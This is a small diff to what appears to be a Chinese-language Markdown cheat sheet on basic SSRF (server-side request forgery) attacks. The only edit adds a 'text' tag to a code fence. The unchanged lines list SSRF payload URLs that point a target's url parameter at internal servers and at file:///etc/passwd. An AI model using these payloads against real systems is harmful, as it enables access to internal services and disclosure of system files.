@@ -2,7 +2,7 @@
 
 ## 1. 基础SSRF攻击
 
-```
+```text
 http://target.com/url?url=http://internal-server/
 http://target.com/url?url=file:///etc/passwd
 http://target.com/url?url=ftp://internal-server/
